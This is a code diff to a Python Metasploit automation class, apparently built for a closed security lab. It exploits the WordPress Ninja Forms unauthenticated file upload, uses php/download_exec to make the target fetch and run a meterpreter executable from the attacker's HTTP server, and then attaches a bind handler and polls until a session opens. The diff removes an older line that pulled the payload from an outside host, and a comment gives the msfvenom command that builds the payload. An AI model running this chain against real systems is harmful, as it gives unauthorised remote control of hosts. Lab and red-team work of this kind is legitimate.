@@ -22,6 +22,7 @@ class MsfModuleMixin:
 
         logger: logging.Logger
         lhost: str
+        client: Any
 
         def run_module(self, module_type: str, module_name: str, module_params: dict[str, Any], payload_name: str | None = None, payload_params: dict[str, Any] | None = None, forced_params: dict[str, Any] | None = None, run_with_console: bool = True, verbose: bool = False) -> Any: ...
         def get_session_id(self, result: str, rhost: str) -> str | None: ...
@@ -52,25 +53,50 @@ class MsfModuleMixin:
         return self.get_session_id(result, rhost)
 
     def exploit_wp_ninja_forms_unauthenticated_file_upload(self, rhost: str) -> str | None:
-        result = self.run_module(
+        # The Ninja Forms unauthenticated upload yields PHP execution as the WAMP
+        # service account (NT AUTHORITY\LOCAL SERVICE); php/download_exec then pulls
+        # a Windows meterpreter exe (bind_tcp, LPORT 4444) onto the target and runs
+        # it. The exe is served by the attacker over HTTP (attacker/bootstrap.sh)
+        # because the lab has no internet, so the payload cannot come from a public
+        # URL. The exe was generated with
+        # `msfvenom -p windows/meterpreter/bind_tcp LPORT=4444 -f exe`.
+        self.run_module(
                 module_type = 'exploit',
                 module_name = 'multi/http/wp_ninja_forms_unauthenticated_file_upload',
                 module_params = {'RHOSTS': rhost, 'TARGETURI': '/wordpress/', 'FORM_PATH': 'index.php/king-of-hearts/', 'RPORT': '80', 'AllowNoCleanup': True},
                 payload_name = 'php/download_exec',
-                payload_params = {'URL': 'http://joo5dahp.wz.cz/7FxWg5fH.exe'}
-                # this binary was generated with `msfvenom -p windows/meterpreter/bind_tcp  -f exe -o 7FxWg5fH.exe`
+                payload_params = {'URL': f'http://{self.lhost}:8000/windows_bind_meterpreter_4444.exe'},
         )
 
-        # start the handler
-        result = self.run_module(
-                        module_type = 'exploit',
-                        module_name = 'multi/handler',
-                        module_params = {},
-                        payload_name = 'windows/meterpreter/bind_tcp',
-                        payload_params = {'RHOST': rhost, 'LPORT': 4444},
-                )
+        # Give the target time to download and run the exe (which binds 4444), then
+        # connect the matching bind handler as a background job. The shared console
+        # does not reliably apply a configured bind payload to multi/handler.
+        time.sleep(15)
+        return self._run_bind_handler(rhost, 'windows/meterpreter/bind_tcp', 4444)
 
-        return self.get_session_id(result, rhost)
+    def _run_bind_handler(self, rhost: str, payload_name: str, lport: int, retries: int = 18, delay: int = 5) -> str | None:
+        """Attach a bind handler as a background job and return the new session id.
+
+        multi/handler run on the shared console falls back to the framework's
+        default payload, so the bind payload is configured on a job instead and we
+        poll the session list for the session it opens on ``rhost``.
+        """
+        sessions_before = set(self.get_sessions().keys())
+        handler = self.client.modules.use('exploit', 'multi/handler')
+        payload = self.client.modules.use('payload', payload_name)
+        payload['RHOST'] = rhost
+        payload['LPORT'] = lport
+        handler.execute(payload=payload)
+
+        for _ in range(retries):
+            time.sleep(delay)
+            new_sessions = set(self.get_sessions().keys()) - sessions_before
+            on_host = [s for s in new_sessions
+                       if self.get_sessions()[s].get('session_host') == rhost
+                       or self.get_sessions()[s].get('target_host') == rhost]
+            if on_host:
+                return str(sorted(on_host, key=int)[-1])
+        return None
 
 
     def exploit_elasticsearch_script_mvel_rce(self, rhost: str) -> str | None:
